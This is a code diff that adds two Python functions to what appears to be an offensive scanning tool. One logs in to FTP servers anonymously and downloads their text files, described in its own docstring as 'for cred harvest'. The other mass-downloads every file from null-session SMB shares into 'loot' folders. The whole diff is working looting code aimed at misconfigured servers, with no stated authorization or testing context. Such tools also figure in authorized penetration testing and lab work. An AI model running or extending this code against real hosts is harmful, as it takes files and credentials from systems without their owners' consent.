@@ -92,6 +92,80 @@ def ftp_anon(host: str, timeout: int = 8):
     return found
 
 
+def ftp_texts(host: str, timeout: int = 8):
+    """Return [(name, text)] of readable text files over anonymous FTP (for cred harvest)."""
+    texts = []
+    try:
+        ftp = FTP(); ftp.connect(host, 21, timeout=timeout); ftp.login()
+    except Exception:                           # noqa: BLE001
+        return texts
+    files = []
+
+    def walk(path="", depth=0):
+        if depth > 3:
+            return
+        try:
+            items = ftp.nlst(path)
+        except Exception:                       # noqa: BLE001
+            return
+        for it in items:
+            name = it.split("/")[-1]
+            if name in (".", ".."):
+                continue
+            full = (path + "/" + name) if path else name
+            try:
+                cur = ftp.pwd(); ftp.cwd("/" + full.lstrip("/")); ftp.cwd(cur)
+                walk(full, depth + 1)
+            except Exception:                   # noqa: BLE001
+                files.append(full)
+
+    walk()
+    for f in files[:60]:
+        buf = io.BytesIO()
+        try:
+            ftp.retrbinary(f"RETR /{f.lstrip('/')}", buf.write)
+            t = _texty(f, buf.getvalue()[:200000])
+            if t:
+                texts.append((f, t))
+        except Exception:                       # noqa: BLE001
+            pass
+    try:
+        ftp.quit()
+    except Exception:                           # noqa: BLE001
+        pass
+    return texts
+
+
+def smb_texts(host: str, timeout: int = 30):
+    """Return [(name, text)] of readable text files from null-session SMB shares."""
+    import re
+    texts = []
+    try:
+        r = subprocess.run(["smbclient", "-N", "-g", "-L", f"//{host}"],
+                           capture_output=True, text=True, timeout=timeout)
+    except Exception:                           # noqa: BLE001
+        return texts
+    for sh in re.findall(r"Disk\|([^|]+)\|", r.stdout):
+        if sh.lower() in ("print$", "ipc$"):
+            continue
+        d = tempfile.mkdtemp(prefix="loot_smb_")
+        try:
+            subprocess.run(["smbclient", f"//{host}/{sh}", "-N", "-c",
+                            f"lcd {d}; recurse ON; prompt OFF; mget *"],
+                           capture_output=True, text=True, timeout=timeout)
+        except Exception:                       # noqa: BLE001
+            continue
+        for fp in glob.glob(d + "/**/*", recursive=True):
+            if os.path.isfile(fp) and os.path.getsize(fp) < 300000:
+                try:
+                    t = _texty(os.path.basename(fp), open(fp, "rb").read())
+                    if t:
+                        texts.append((f"{sh}/{os.path.basename(fp)}", t))
+                except Exception:               # noqa: BLE001
+                    pass
+    return texts
+
+
 def smb_null(host: str, timeout: int = 30):
     found = []
     try:
